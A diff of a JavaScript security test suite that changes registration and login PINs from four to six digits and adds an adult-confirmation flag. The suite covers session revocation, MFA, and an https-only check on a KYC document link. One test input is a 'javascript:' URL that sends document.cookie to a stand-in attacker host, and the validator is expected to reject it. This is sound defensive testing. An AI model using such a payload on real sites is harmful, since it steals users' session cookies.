@@ -16,7 +16,7 @@ async function registeredBetter() {
   const agent = request.agent(app);
   const res = await agent
     .post('/api/auth/register/better')
-    .send({ fullName: 'Hardening Test', phone: `0941000000${counter}`, pin: '1234' });
+    .send({ fullName: 'Hardening Test', phone: `0941000000${counter}`, pin: '123456', confirmAdult: true });
   return { agent, userId: res.body.user.id, cookies: res.headers['set-cookie'] };
 }
 
@@ -46,12 +46,12 @@ describe('Logout revokes the session server-side (ASVS 3.3.1)', () => {
   it('turning MFA on keeps this device signed in but signs out every other device', async () => {
     const phone = '09430000001';
     await prisma.user.create({
-      data: { role: 'ADMIN', staffRole: 'SUPER_ADMIN', fullName: 'Staff', phone, passwordHash: await password.hash('1234') },
+      data: { role: 'ADMIN', staffRole: 'SUPER_ADMIN', fullName: 'Staff', phone, passwordHash: await password.hash('123456') },
     });
     const thisDevice = request.agent(app);
     const otherDevice = request.agent(app);
-    await thisDevice.post('/api/auth/login').send({ phone, pin: '1234' });
-    await otherDevice.post('/api/auth/login').send({ phone, pin: '1234' });
+    await thisDevice.post('/api/auth/login').send({ phone, pin: '123456' });
+    await otherDevice.post('/api/auth/login').send({ phone, pin: '123456' });
 
     const { body: setup } = await thisDevice.post('/api/auth/mfa/setup');
     const code = await totpGenerate({ secret: setup.secret, crypto: cryptoPlugin, base32: base32Plugin });
@@ -165,7 +165,7 @@ describe('User-supplied links must be https (ASVS 5.1.3)', () => {
     const res = await request(app).post('/api/auth/register/boardman').send({
       fullName: 'Link Test',
       phone: '09420000001',
-      pin: '1234',
+      pin: '123456', confirmAdult: true,
       businessLocation: 'Lagos',
       kycDocumentUrl: 'javascript:fetch("https://evil.example/?c="+document.cookie)',
     });
@@ -177,7 +177,7 @@ describe('User-supplied links must be https (ASVS 5.1.3)', () => {
     const res = await request(app).post('/api/auth/register/boardman').send({
       fullName: 'Link Test',
       phone: '09420000002',
-      pin: '1234',
+      pin: '123456', confirmAdult: true,
       businessLocation: 'Lagos',
       kycDocumentUrl: 'https://storage.example.com/kyc/doc.pdf',
     });
